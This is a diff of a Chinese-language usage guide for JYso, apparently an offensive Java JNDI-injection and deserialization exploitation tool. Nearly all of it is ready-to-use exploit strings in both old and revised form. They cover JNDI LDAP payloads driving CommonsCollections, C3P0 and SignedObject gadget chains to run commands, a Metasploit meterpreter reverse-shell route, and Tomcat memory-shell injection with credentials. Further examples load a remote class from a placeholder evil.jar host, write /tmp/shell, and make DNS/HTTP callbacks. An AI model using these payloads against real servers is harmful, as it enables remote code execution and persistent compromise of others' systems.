@@ -2,14 +2,12 @@
 
 ```payload不区分大小写```
 
-```所有使用示例，用的是Yakit的FUZZ语法```
-
 使用 ```java -jar JYso-[version].jar --jndi -h``` 查看参数说明，其中 ```--ip``` 参数为必选参数
 
 ```
 Usage: java -jar JYso-[version].jar --jndi [options]
   Options:
-  * -i,  --ip       Local ip address  (default: 0.0.0.0)
+  * -i,  --ip       Local ip address  (default: 127.0.0.1)
     -rP, --rmiPort  rmi bind port (default: 1099)
     -lP, --ldapPort Ldap bind port (default: 1389)
     -hP, --httpPort Http bind port (default: 3456)
@@ -36,7 +34,7 @@ java -jar JYso-[version].jar --jndi -i 127.0.0.1 -u "dc=ex" -p "123456"
 
 先发http请求参数，在发jndi payload
 ```
-${jndi:ldap://127.0.0.1:1389/Deserialization/CommonsCollections6/sethttp}
+jndi:ldap://127.0.0.1:1389/Deserialization/CommonsCollections6/sethttp
 ```
 ```shell
 http://127.0.0.1:3456/setPathAlias?a=whoami
@@ -124,7 +122,7 @@ public class Main {
 
 + 对于路由完全不可控的情况下，从http处获取
 ```shell
-${jndi:ldap://127.0.0.1:1389/}
+jndi:ldap://127.0.0.1:1389/
 ```
 ```shell
 http://127.0.0.1:3456/setRoute?a=Deserialization/CommonsCollections6/command/Base64/d2hvYW1p
@@ -156,22 +154,13 @@ http://127.0.0.1:3456/setRoute?a=Deserialization/CommonsCollections6/command/Bas
 
 + 直接命令执行示例：
 ```
-{{url
-  (${jndi:ldap://0.0.0.0:1389/TomcatBypass/command/Base64/{{base64
-      (ping xxx.dnstunnel.run)
-  }}})
-}}
+ldap://127.0.0.1:1389/TomcatBypass/command/Base64/[base64_encoded_cmd]
 ```    
 
 + Echo示例：
 ```
-{{url
-    (${jndi:ldap://0.0.0.0:1389/TomcatBypass/TomcatEcho})
-}}
-
-{{url
-    (${jndi:ldap://0.0.0.0:1389/Basic/TomcatEcho})
-}}
+jndi:ldap://127.0.0.1:1389/TomcatBypass/TomcatEcho
+jndi:ldap://127.0.0.1:1389/Basic/TomcatEcho
 ```
 
 效果图：
@@ -179,10 +168,9 @@ http://127.0.0.1:3456/setRoute?a=Deserialization/CommonsCollections6/command/Bas
 ![](https://gallery-1304405887.cos.ap-nanjing.myqcloud.com/markdown%E5%BE%AE%E4%BF%A1%E6%88%AA%E5%9B%BE_20230627112538.png)
 
 - 支持tomcatBypass路由直接上线msf：
-
+- 使用msf的java/meterpreter/reverse_tcp开启监听
 ```
-  使用msf的java/meterpreter/reverse_tcp开启监听
-  ldap://127.0.0.1:1389/TomcatBypass/Meterpreter/msf/[msfip]/[msfport]
+ldap://127.0.0.1:1389/TomcatBypass/Meterpreter/msf/[msf_ip]/[msf_port]
 ```
 
 ---
@@ -215,16 +203,13 @@ http://127.0.0.1:3456/setRoute?a=Deserialization/CommonsCollections6/command/Bas
 - ht：隐藏内存外壳，输入1:write /jre/lib/charsets.jar 2:write /jre/classes/
 
 + 内存马使用示例：
-
-```go
-// 加参数
-{{url
-    (${jndi:ldap://0.0.0.0:1389/Basic/tomcatfilterjmx/shell/-u path223 -pw 123456 -r tth.cn})
-}}
-// 默认加载
-{{url
-    (${jndi:ldap://0.0.0.0:1389/Basic/tomcatfilterjmx/shell})
-}}
++ 加参数
+```
+jndi:ldap://127.0.0.1:1389/Basic/tomcatfilterjmx/shell/-u path223 -pw 123456 -r tth.cn
+```
++ 默认加载
+```
+jndi:ldap://127.0.0.1:1389/Basic/tomcatfilterjmx/shell
 ```
 
 内存马说明：
@@ -269,11 +254,7 @@ http://127.0.0.1:3456/setRoute?a=Deserialization/CommonsCollections6/command/Bas
 TS ：Thread Sleep - 通过 Thread.sleep() 的方式来检查是否存在反序列化漏洞，使用命令：TS-10
 
 ```
-{{url
-    (${jndi:ldap://0.0.0.0:1389/Deserialization/Clojure/command/Base64/{{base64
-        (TS-10)
-    }}})
-}}
+jndi:ldap://127.0.0.1:1389/Deserialization/Clojure/command/Base64/TS-10
 ```
 
 RC ：Remote Call - 通过 URLClassLoader.loadClass()
@@ -282,31 +263,19 @@ RC ：Remote Call - 通过 URLClassLoader.loadClass()
 换成CS或者MSF生成的JAR包，即可完成一键上线。
 
 ```
-{{url
-    (${jndi:ldap://0.0.0.0:1389/Deserialization/Clojure/command/Base64/{{base64
-        (RC-http://xxxx.com/evil.jar#EvilClass)
-    }}})
-}}
+jndi:ldap://127.0.0.1:1389/Deserialization/Clojure/command/Base64/RC-http://xxxx.com/evil.jar#EvilClass
 ```
 
 WF ：Write File - 通过 FileOutputStream.write() 来写入文件，使用命令：WF-/tmp/shell#123
 
 ```
-{{url
-    (${jndi:ldap://0.0.0.0:1389/Deserialization/Clojure/command/Base64/{{base64
-        (WF-/tmp/shell#123)
-    }}})
-}}
+jndi:ldap://127.0.0.1:1389/Deserialization/Clojure/command/Base64/WF-/tmp/shell#123
 ```
 
 其他：普通命令执行 - 通过 ProcessBuilder().start() 执行系统命令，使用命令 whoami
 
 ```
-{{url
-    (${jndi:ldap://0.0.0.0:1389/Deserialization/Clojure/command/Base64/{{base64
-        (whoami)
-    }}})
-}}
+jndi:ldap://127.0.0.1:1389/Deserialization/Clojure/command/Base64/whoami
 ```
 
 ---
@@ -322,11 +291,7 @@ WF ：Write File - 通过 FileOutputStream.write() 来写入文件，使用命�
     * C3P04 'c3p0Double-/usr/CC6.ser'
 
 ```
-{{url
-    (${jndi:ldap://0.0.0.0:1389/Deserialization/C3P04/command/Base64/{{base64
-        ([base64_encoded_cmd])
-    }}})
-}}
+jndi:ldap://127.0.0.1:1389/Deserialization/C3P04/command/Base64/[base64_encoded_cmd]
 ```
 
 ---
@@ -352,13 +317,7 @@ WF ：Write File - 通过 FileOutputStream.write() 来写入文件，使用命�
 * SignedObjectPayload -> 'CC:CommonsCollections6:b3BlbiAtYSBDYWxjdWxhdG9yLmFwcA==:1:10000' 最后两个参数是反序列化的类型
 
 ```
-{{url
-    (${jndi:ldap://0.0.0.0:1389/Deserialization/SignedObject/command/Base64/{{base64
-        (CC:commonscollections6:{{base64
-            (open -a Calculator.app)
-        }}1::10000)
-    }}})
-}}
+jndi:ldap://127.0.0.1:1389/Deserialization/SignedObject/command/Base64/CC:commonscollections6:[base64_encoded_cmd]:1::10000)
 ```
 
 ---
@@ -446,26 +405,16 @@ WF ：Write File - 通过 FileOutputStream.write() 来写入文件，使用命�
 * 使用示例：
 
 ```
-{{url
-  (${jndi:ldap://0.0.0.0:1389/Deserialization/[GadgetType]/command/Base64/{{base64
-      (base64_encoded_cmd#-a -o)
-  }}})
-}}
+jndi:ldap://127.0.0.1:1389/Deserialization/[GadgetType]/command/Base64/[base64_encoded_cmd]
  ```
-
+加参数
 ```
-{{url
-  (${jndi:ldap://0.0.0.0:1389/Deserialization/[GadgetType]/command/cmd#-a -o})
-}}
+jndi:ldap://127.0.0.1:1389/Deserialization/[GadgetType]/command/cmd#-a -o}
  ```
 
 当命令中有`?`时base64编码出现`/`导致出现BUG时使用，命令需要Base64编码两次。
 ```
-{{url
-  (${jndi:ldap://0.0.0.0:1389/Deserialization/[GadgetType]/command/Base64Two/{{base64
-      (base64_encoded_cmd#-a -o)
-  }}})
-}}
+jndi:ldap://127.0.0.1:1389/Deserialization/[GadgetType]/command/Base64Two/base64_encoded_cmd#-a -o
 ```
 
 * 效果图
@@ -491,94 +440,58 @@ WF ：Write File - 通过 FileOutputStream.write() 来写入文件，使用命�
 TS ：Thread Sleep - 通过 Thread.sleep() 的方式来检查是否存在反序列化漏洞，使用命令：TS-10
 
 ```
-{{url
-    (${jndi:ldap://0.0.0.0:1389/Deserialization/CommonsCollections1/command/Base64/{{base64
-        (TS-10)
-    }}})
-}}
+jndi:ldap://127.0.0.1:1389/Deserialization/CommonsCollections1/command/Base64/TS-10
 ```
 
 RC ：Remote Call - 通过 URLClassLoader.loadClass()
 来调用远程恶意类并初始化，使用命令：RC-http://xxxx.com/evil.jar#EvilClass
 
 ```
-{{url
-    (${jndi:ldap://0.0.0.0:1389/Deserialization/CommonsCollections1/command/Base64/{{base64
-        (RC-http://xxxx.com/evil.jar#EvilClass)
-    }}})
-}}
+jndi:ldap://127.0.0.1:1389/Deserialization/CommonsCollections1/command/Base64/RC-http://xxxx.com/evil.jar#EvilClass
 ```
 
 WF ：Write File - 通过 FileOutputStream.write() 来写入文件，使用命令：WF-/tmp/shell#d2hvYW1p
 
 ```
-{{url
-    (${jndi:ldap://0.0.0.0:1389/Deserialization/CommonsCollections1/command/Base64/{{base64
-        (WF-/tmp/shell#d2hvYW1p)
-    }}})
-}}
+jndi:ldap://127.0.0.1:1389/Deserialization/CommonsCollections1/command/Base64/WF-/tmp/shell#d2hvYW1p
 ```
 
 PB ：ProcessBuilder 通过 ProcessBuilder.start() 来执行系统命令，使用命令 ```PB-lin-d2hvYW1p``` / ```PB-win-d2hvYW1p```
 分别在不同操作系统执行命令
 
 ```
-{{url
-    (${jndi:ldap://0.0.0.0:1389/Deserialization/CommonsCollections1/command/Base64/{{base64
-        (PB-lin-b3BlbiAtYSBDYWxjdWxhdG9yLmFwcA==)
-    }}})
-}}
+jndi:ldap://127.0.0.1:1389/Deserialization/CommonsCollections1/command/Base64/PB-lin-b3BlbiAtYSBDYWxjdWxhdG9yLmFwcA==
 ```
 
 SE ：ScriptEngine - 通过 ScriptEngineManager.getEngineByName('js').eval() 来解析 JS 代码调用 Runtime 执行命令，使用命令
 SE-d2hvYW1
 
 ```
-{{url
-    (${jndi:ldap://0.0.0.0:1389/Deserialization/CommonsCollections1/command/Base64/{{base64
-        (SE-d2hvYW1)
-    }}})
-}}
+jndi:ldap://127.0.0.1:1389/Deserialization/CommonsCollections1/command/Base64/SE-d2hvYW1
 ```
 
 DL ：DNS LOG - 通过 InetAddress.getAllByName() 来触发 DNS 解析，使用命令 DL-xxxdnslog.cn
 
 ```
-{{url
-    (${jndi:ldap://0.0.0.0:1389/Deserialization/CommonsCollections1/command/Base64/{{base64
-        (DL-xxxdnslog.cn)
-    }}})
-}}
+jndi:ldap://127.0.0.1:1389/Deserialization/CommonsCollections1/command/Base64/DL-xxxdnslog.cn
 ```
 
 HL ：HTTP LOG - 通过 URL.getContent() 来触发 HTTP LOG，使用命令 HL-http://xxx.com
 
 ```
-{{url
-    (${jndi:ldap://0.0.0.0:1389/Deserialization/CommonsCollections1/command/Base64/{{base64
-        (HL-http://xxx.com)
-    }}})
-}}
+jndi:ldap://127.0.0.1:1389/Deserialization/CommonsCollections1/command/Base64/HL-http://xxx.com
 ```
 
 BC ：BCEL Classloader - 通过 ..bcel...ClassLoader.loadClass().newInstance() 来加载 BCEL 类字节码，使用命令 BC-$BCEL$xxx
 
 ```
-{{url
-    (${jndi:ldap://0.0.0.0:1389/Deserialization/CommonsCollections1/command/Base64/{{base64
-        (BC-$BCEL$xxx)
-    }}})
-}}
+jndi:ldap://127.0.0.1:1389/Deserialization/CommonsCollections1/command/Base64/BC-$BCEL$xxx
 ```
 
 其他：普通命令执行 - 通过 Runtime.getRuntime().exec() 执行系统命令，使用命令 whoami
 
 ```
-{{url
-    (${jndi:ldap://0.0.0.0:1389/Deserialization/CommonsCollections1/command/Base64/{{base64
-        (whoami)
-    }}})
-}}
+jndi:ldap://127.0.0.1:1389/Deserialization/CommonsCollections1/command/Base64/whoami
 ```
 
 ## 1.6 其他利用链拓展
@@ -586,11 +499,7 @@ BC ：BCEL Classloader - 通过 ..bcel...ClassLoader.loadClass().newInstance() �
 对于除了以上的利用链,使用的是 `TemplatesImpl` 类来实现。
 
 ```
-{{url
-    (${jndi:ldap://0.0.0.0:1389/Deserialization/CommonsCollections3/command/Base64/{{base64
-        (whoami)
-    }}})
-}}
+jndi:ldap://127.0.0.1:1389/Deserialization/CommonsCollections3/command/Base64/whoami
 ```
 
 ## 1.7 任意自定义代码
@@ -605,11 +514,7 @@ BC ：BCEL Classloader - 通过 ..bcel...ClassLoader.loadClass().newInstance() �
 **class 类文件绝对路径**
 
 ```
-{{url
-  (${jndi:ldap://0.0.0.0:1389/Deserialization/CommonsCollections3/command/Base64/{{base64
-      (LF#/tmp/evil.class-org)
-  }}})
-}}
+jndi:ldap://127.0.0.1:1389/Deserialization/CommonsCollections3/command/Base64/LF#/tmp/evil.class-org
 ```
 
 ## 1.8 利用链探测
@@ -626,11 +531,7 @@ BC ：BCEL Classloader - 通过 ..bcel...ClassLoader.loadClass().newInstance() �
 + 指定类：使用对应链中的关键字 CommonsCollections24:xxxx.dns.log 。
 
 ```
-{{url
-    (${jndi:ldap://0.0.0.0:1389/Deserialization/URLDNS/command/Base64/{{base64
-        (all:xxxxxx.dns.log)
-    }}})
-}}
+jndi:ldap://127.0.0.1:1389/Deserialization/URLDNS/command/Base64/all:xxxxxx.dns.log
 ```
 
 | DNSLOG 关键字                                  | 对应链                     | 关键类                                                                                                                                                                               | 备注                                                                                 |
